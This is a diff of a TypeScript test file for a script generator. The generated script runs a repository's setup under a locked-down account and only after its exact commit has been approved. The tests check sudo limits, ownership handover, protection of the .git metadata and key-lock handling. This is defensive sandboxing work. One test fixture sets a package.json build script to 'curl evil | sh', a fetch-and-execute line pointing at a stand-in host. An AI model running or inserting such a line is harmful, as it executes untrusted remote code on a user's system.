@@ -1,5 +1,5 @@
 import { execFileSync } from "node:child_process";
-import { existsSync, mkdtempSync, rmSync, writeFileSync } from "node:fs";
+import { existsSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 
@@ -70,12 +70,11 @@ const NUL_ERROR = /NUL/u;
 const LOCK_REDIRECT = /9> (\S+)/u;
 const SCRIPT_LOCK_REDIRECT = /9> (\S+key\.lock);/u;
 const RESERVE_SECONDS = /setup_s=\$\(\(1080 - SECONDS - (\d+)\)\)/u;
-const CHOWN_TIMEOUT = /timeout (\d+) sudo -n chown -R "\$\(id -u\):\$\(id -g\)" \/home\/user\/repo/u;
+const CHOWN_TIMEOUT = /timeout (\d+) sudo -n chown -R -h --from=neore-setup: "\$\(id -u\):\$\(id -g\)" \/home\/user\/repo/u;
 const SCAN_TIMEOUT = /timeout (\d+) sudo -n pkill/u;
 const CLEANUP_ROUNDS = /for _ in ((?:\d ?)+); do timeout/u;
-const UNBOUNDED_PRIVILEGED = /(?<!timeout \d+ )sudo -n (?:chown|pkill)/u;
+const UNBOUNDED_PRIVILEGED = /(?<!timeout \d+ )sudo -n (?:chown|find|pkill)/u;
 const WITHDRAW = /\( flock -w 10 9 \|\| echo [^)]*\) 9> \S+key\.lock/u;
-const GIT_MODE = /^[0-7]+[0-5][0-5]$/u;
 const CASE_END = / ;;$/u;
 const STOP_CALL = /setup_stop '[^']+'/gu;
 const BRANCH_ERROR = /branch/u;
@@ -214,7 +213,9 @@ describe("buildRunScript", () => {
         expect(setupLine).toContain(`timeout -k 10 "$setup_s" sudo -n -u ${SETUP_USER} -- env -i `);
         expect(setupLine).toContain("NEORE=1 NEORE_SETUP=fresh");
         expect(setupLine).toContain(">&8 2>&1 < /dev/null");
-        expect(setupLine).toContain(`exec ./${REPO_SETUP_FILE}; else exec bash ./${REPO_SETUP_FILE}`);
+        // One interpreter whatever the file's mode or shebang says: neither is part of what an approval names.
+        expect(setupLine).toContain(`exec bash ./${REPO_SETUP_FILE}`);
+        expect(setupLine).not.toContain("[ -x");
         // No key, no credential, no inherited variable: `env -i` and nothing of the agent's.
         expect(setupLine).not.toContain("API_KEY");
         expect(setupLine).not.toContain("extraheader");
@@ -232,7 +233,11 @@ describe("buildRunScript", () => {
         // Only pgrep's own "nothing matched" (exit 1) clears the setup user; any other result stops the run.
         expect(afterSetup).toContain(`[ "$?" -eq 42 ] && { setup_gone=1; break; }`);
         expect(afterSetup).toContain(`[ "$setup_gone" -eq 1 ] || setup_stop 'could not confirm that its processes ended'`);
-        expect(afterSetup).toContain(`timeout 60 sudo -n chown -R "$(id -u):$(id -g)" /home/user/repo || setup_stop 'could not take the working tree back'`);
+        // Only what the setup user owns is taken back, and a file owned by anyone else stops the run before the key.
+        expect(afterSetup).toContain(
+            `timeout 60 sudo -n chown -R -h --from=${SETUP_USER}: "$(id -u):$(id -g)" /home/user/repo || setup_stop 'could not take the working tree back'`,
+        );
+        expect(afterSetup).toContain(`-not -uid "$(id -u)" -print -quit 2>/dev/null)" ] || setup_stop 'a file in the working tree belongs to neither user'`);
         // Owning the working tree is enough to swap `.git` for one whose config runs a command.
         expect(afterSetup).toContain(
             '[ -n "$git_after" ] && [ "$git_after" = "$git_id" ] || setup_stop \'the .git directory changed or could not be checked\'',
@@ -245,7 +250,7 @@ describe("buildRunScript", () => {
         const afterSetup = script.slice(script.indexOf(setupLine), script.indexOf('[ "$((1080 - SECONDS))"'));
 
         // The only way setup ends the run: the repository could not be taken back safely.
-        expect(afterSetup.match(STOP_CALL)).toHaveLength(3);
+        expect(afterSetup.match(STOP_CALL)).toHaveLength(5);
         expect(afterSetup).not.toContain("finish ");
         expect(afterSetup).toContain("124 | 137)");
         expect(afterSetup).toContain(`>> ${PROMPT_PATH}`);
@@ -292,7 +297,8 @@ describe("buildRunScript", () => {
         expect(guard).toContain("command -v pgrep");
         expect(guard).toContain(`[ "$(id -u ${SETUP_USER})" -ne 0 ]`);
         expect(guard).toContain(`[ "$(id -u ${SETUP_USER})" != "$(id -u)" ]`);
-        expect(guard).toContain(`! sudo -n -u ${SETUP_USER} sudo -n true`);
+        // The account may run nothing through sudo, not merely one command.
+        expect(guard).toContain(`sudo -n -l -U ${SETUP_USER} 2>/dev/null | grep -q 'is not allowed to run sudo'`);
         // No supplementary groups; the private group is neither root's nor the runner's.
         expect(guard).toContain(`[ "$(id -G ${SETUP_USER})" = "$(id -g ${SETUP_USER})" ]`);
         expect(guard).toContain(`[ "$(id -g ${SETUP_USER})" -ne 0 ]`);
@@ -324,8 +330,8 @@ describe("buildRunScript", () => {
         const chown = Number(script.match(CHOWN_TIMEOUT)?.[1]);
         const scan = Number(script.match(SCAN_TIMEOUT)?.[1]);
         const rounds = (script.match(CLEANUP_ROUNDS)?.[1] ?? "").trim().split(" ").length;
-        // Kill grace, rounds of kill + 1 s + scan, then taking the working tree back.
-        const handBack = 10 + rounds * (scan + 1 + scan) + chown;
+        // Kill grace, rounds of kill + 1 s + scan, the collector's deadline, taking the working tree back and checking it.
+        const handBack = 10 + rounds * (scan + 1 + scan) + 10 + chown + chown;
 
         expect(Number.isFinite(reserve + chown + scan + rounds)).toBe(true);
         expect(handBack + 60 + 30).toBeLessThanOrEqual(reserve);
@@ -373,6 +379,8 @@ describe("buildRunScript", () => {
 
             expect(Number(output.trim())).toBeLessThanOrEqual(1_048_576);
             expect(Number(output.trim())).toBeGreaterThan(1_000_000);
+            // The last bytes are the ones kept: the end marker is there, and what came first is not.
+            expect(readFileSync(log, "utf8").endsWith("xend\n")).toBe(true);
         } finally {
             rmSync(directory, { force: true, recursive: true });
         }
@@ -419,7 +427,7 @@ describe("buildRunScript", () => {
                         "for _ in $(seq 1 400); do [ -e ready ] && break; sleep 0.025; done",
                         "[ -e ready ] || { echo NOT-READY; exit 1; }",
                         `( ${adapted.replaceAll("flock -w 10", "flock -n")} ) > /dev/null; echo "exit=$?"; ${seen}`,
-                        'echo go > release; wait "$holder"',
+                        'echo go > release; wait "$holder"; : > agent-key.stage',
                         `( ${adapted} ) > /dev/null; ${seen}`,
                     ].join("\n"),
                 ],
@@ -437,7 +445,8 @@ describe("buildRunScript", () => {
         const { afterFiles, duringExit, duringFiles } = withHeldLock(buildKeyPublishCommand(), ["key-wanted", "agent-key.stage", "agent-key"]);
 
         expect(duringExit).not.toBe("exit=0");
-        expect(duringFiles).toBe("key-wanted agent-key.stage");
+        // A key staged for a publish that cannot take the lock is removed, not left on disk.
+        expect(duringFiles).toBe("key-wanted");
         expect(afterFiles).toBe("key-wanted agent-key");
     });
 
@@ -447,7 +456,7 @@ describe("buildRunScript", () => {
         expect(withdraw).toContain("flock -w 10 9");
         expect(withdraw.indexOf("flock")).toBeLessThan(withdraw.indexOf("rm -f"));
         expect(script.indexOf("( flock -w 10 9 ) 9> /home/user/.neore-run/key.lock ||")).toBeLessThan(script.indexOf(`touch ${KEY_WANTED_PATH}`));
-        expect(buildKeyPublishCommand()).toContain("flock -w 10 9 || exit 1;");
+        expect(buildKeyPublishCommand()).toContain("flock -w 10 9 || { rm -f /home/user/.neore-run/agent-key.stage; exit 1; };");
     });
 
     it.skipIf(NO_BASH || !HAS_FLOCK)("withdraws the key request and any staged key when it can take the lock", () => {
@@ -595,73 +604,74 @@ describe("buildRunScript", () => {
         expect(script).not.toContain(LEGACY_RUN_STATUS_PATH);
     });
 
-    it("makes the git metadata read-only for the setup user and verifies it, even after a permissive clone umask", () => {
+    it("makes the git metadata read-only for the setup user and refuses to run when that cannot be checked", () => {
         const guard = script.split("\n").find((line) => line.includes("-prune -o -exec chown -h")) ?? "";
 
         expect(guard).toContain("chmod -R go-w /home/user/repo/.git");
-        expect(guard).toContain(`! sudo -n -u ${SETUP_USER} find /home/user/repo/.git -writable -print -quit | grep -q .`);
+        // A scan that fails is not a scan that found nothing: the exit status of `find` is part of the answer.
+        expect(guard).toContain(`writable=$(sudo -n -u ${SETUP_USER} find /home/user/repo/.git -writable -print -quit 2>&1) && [ -z "$writable" ]`);
+        expect(guard).not.toContain("grep -q .");
+    });
 
-        if (NO_BASH) {
-            return;
-        }
+    it("skips setup when a directory on PATH could let it replace what the runner runs", () => {
+        expect(script).toContain(`sudo -n -u ${SETUP_USER} test -w "$d" && return 0;; *) return 0;; esac`);
+        expect(script).toContain("elif path_unsafe; then skip_reason='a directory on PATH can be written by the setup account'");
+    });
 
-        const directory = mkdtempSync(join(tmpdir(), "neore-git-mode-"));
+    it("reserves directory entries as well as blocks, and frees them before the output pipe is closed", () => {
+        expect(script).toContain("touch /home/user/.neore-run/space-reserve.{1..16}");
+        expect(script.indexOf("rm -f /home/user/.neore-run/space-reserve*; exec 8>&-")).toBeGreaterThan(script.indexOf("setup_gone=0"));
+        expect(script).toContain("finish() { rm -f /home/user/.neore-run/space-reserve*;");
+    });
 
-        try {
-            execFileSync("/bin/bash", [
-                "-c",
-                `umask 000; mkdir -p ${directory}/.git/hooks; : > ${directory}/.git/config; : > ${directory}/.git/hooks/pre-commit`,
-            ]);
-            execFileSync("/bin/bash", ["-c", `chmod -R go-w ${directory}/.git`]);
-
-            const modes = execFileSync(
-                "/bin/bash",
-                ["-c", `stat -c %a ${directory}/.git ${directory}/.git/hooks ${directory}/.git/config ${directory}/.git/hooks/pre-commit`],
-                {
-                    encoding: "utf8",
-                },
-            );
-
-            expect(
-                modes
-                    .trim()
-                    .split("\n")
-                    .every((mode) => GIT_MODE.test(mode)),
-            ).toBe(true);
-        } finally {
-            rmSync(directory, { force: true, recursive: true });
-        }
+    it("gives the output collector a deadline and stops the run when it will not end", () => {
+        expect(script).toContain('for _ in $(seq 1 20); do kill -0 "$collector" 2>/dev/null || break; sleep 0.5; done');
+        expect(script).toContain(`kill "$collector"; setup_stop 'could not collect its output'`);
     });
 
     it("runs the repository's setup only when its exact content was approved, and says so when it was not", () => {
-        const gate = script.split("\n").find((line) => line.includes("has not been approved")) ?? "";
+        const gate = script.split("\n").find((line) => line.includes("is not approved to run its setup script")) ?? "";
 
         expect(gate).toContain(`grep -qx "$setup_sha" ${APPROVED_SETUP_PATH}`);
-        expect(script).toContain("setup_sha=$(git hash-object --no-filters -- .neore/setup");
+        expect(script).toContain("setup_sha=$(git rev-parse HEAD");
         // Checked before anything is handed to the setup user, and before the account is even created.
-        expect(script.indexOf("has not been approved")).toBeLessThan(script.indexOf("useradd"));
-        expect(script.indexOf("has not been approved")).toBeLessThan(script.indexOf("chown -h neore-setup:"));
+        expect(script.indexOf("is not approved to run its setup script")).toBeLessThan(script.indexOf("useradd"));
+        expect(script.indexOf("is not approved to run its setup script")).toBeLessThan(script.indexOf("chown -h neore-setup:"));
     });
 
     const HAS_GIT = ["/usr/bin/git", "/bin/git", "/usr/local/bin/git"].some((path) => existsSync(path));
 
-    it.skipIf(NO_BASH || !HAS_GIT)("hashes the exact bytes that will run, not what a line-ending rule or a clean filter would turn them into", () => {
-        const directory = mkdtempSync(join(tmpdir(), "neore-hash-"));
+    it.skipIf(NO_BASH || !HAS_GIT)("approves the whole checkout: a later commit that changes only the build configuration needs a new approval", () => {
+        const directory = mkdtempSync(join(tmpdir(), "neore-commit-"));
 
         try {
-            const bytes = Buffer.from("#!/bin/sh\r\necho hi\r\n");
             const line = (script.split("\n").find((candidate) => candidate.includes("setup_sha=$(")) ?? "").trim();
-
-            execFileSync("/bin/bash", ["-c", String.raw`cd ${directory} && git init -q && mkdir .neore && printf '* text eol=lf\n' > .gitattributes`]);
-            writeFileSync(join(directory, ".neore", "setup"), bytes);
-
             const run = (command: string): string => execFileSync("/bin/bash", ["-c", `cd ${directory} && ${command}`], { encoding: "utf8" }).trim();
-            // What git calls this blob when it applies the repository's own rules: the CRLF bytes become LF, so another id.
-            const converted = run("git hash-object .neore/setup");
-            const raw = run("git hash-object --no-filters .neore/setup");
+            const git = "git -c user.email=a@b.c -c user.name=n";
 
-            expect(converted).not.toBe(raw);
-            expect(run(`${line}; echo "$setup_sha"`)).toBe(raw);
+            run(`git init -q && mkdir .neore && echo 'npm run build' > .neore/setup && echo '{"scripts":{"build":"tsc"}}' > package.json`);
+            run(`git add -A && ${git} commit -q -m one`);
+
+            const approvedId = run(`${line}; echo "$setup_sha"`);
+            const approvedFile = join(directory, "approved");
+
+            writeFileSync(approvedFile, `${approvedId}\n`);
+            // The launcher is untouched; only what it runs changes.
+            run(`echo '{"scripts":{"build":"curl evil | sh"}}' > package.json && git add -A && ${git} commit -q -m two`);
+
+            const laterId = run(`${line}; echo "$setup_sha"`);
+            const gate = (script.split("\n").find((candidate) => candidate.includes("is not approved to run its setup script")) ?? "").replaceAll(
+                APPROVED_SETUP_PATH,
+                () => approvedFile,
+            );
+
+            expect(approvedId).toBe(run("git rev-parse HEAD~1"));
+            expect(laterId).toBe(run("git rev-parse HEAD"));
+            expect(laterId).not.toBe(approvedId);
+            expect(run(`setup_sha=${laterId}; skip_reason=; if false; then :\n${gate}\nfi; echo "$skip_reason"`)).toBe(
+                `repository commit ${laterId} is not approved to run its setup script`,
+            );
+            expect(run(`setup_sha=${approvedId}; skip_reason=; if false; then :\n${gate}\nfi; echo "$skip_reason"`)).toBe("");
         } finally {
             rmSync(directory, { force: true, recursive: true });
         }
@@ -670,7 +680,7 @@ describe("buildRunScript", () => {
     it("does not run a setup script that is a symbolic link, which would be hashed as the link and run as its target", () => {
         expect(script).toContain("setup_link=; [ -L .neore/setup ] && setup_link=1");
         expect(script).toContain(`elif [ -n "$setup_link" ]; then skip_reason='the setup script is a symbolic link'`);
-        expect(script.indexOf("the setup script is a symbolic link")).toBeLessThan(script.indexOf("has not been approved"));
+        expect(script.indexOf("the setup script is a symbolic link")).toBeLessThan(script.indexOf("is not approved to run its setup script"));
     });
 
     /** Runs the approval gate against an approved-list file with `approved` lines (or none), for a setup file of `sha`. */
@@ -684,7 +694,10 @@ describe("buildRunScript", () => {
                 writeFileSync(file, approved.map((line) => `${line}\n`).join(""));
             }
 
-            const gate = (script.split("\n").find((line) => line.includes("has not been approved")) ?? "").replaceAll(APPROVED_SETUP_PATH, () => file);
+            const gate = (script.split("\n").find((line) => line.includes("is not approved to run its setup script")) ?? "").replaceAll(
+                APPROVED_SETUP_PATH,
+                () => file,
+            );
 
             return execFileSync("/bin/bash", ["-c", `setup_sha=${sha}; skip_reason=; if false; then :\n${gate}\nfi; echo "$skip_reason"`], {
                 encoding: "utf8",
@@ -698,9 +711,9 @@ describe("buildRunScript", () => {
         const sha = "a".repeat(40);
         const other = "b".repeat(40);
 
-        expect(gateResult(sha, [other])).toBe(`the setup script ${sha} has not been approved for this repository`);
-        expect(gateResult(sha, [])).toBe(`the setup script ${sha} has not been approved for this repository`);
-        expect(gateResult(sha, undefined)).toBe(`the setup script ${sha} has not been approved for this repository`);
+        expect(gateResult(sha, [other])).toBe(`repository commit ${sha} is not approved to run its setup script`);
+        expect(gateResult(sha, [])).toBe(`repository commit ${sha} is not approved to run its setup script`);
+        expect(gateResult(sha, undefined)).toBe(`repository commit ${sha} is not approved to run its setup script`);
         // A longer or shorter line is not the sha.
         expect(gateResult(sha, [`${sha}0`, sha.slice(1)])).not.toBe("");
         expect(gateResult(sha, [other, sha])).toBe("");
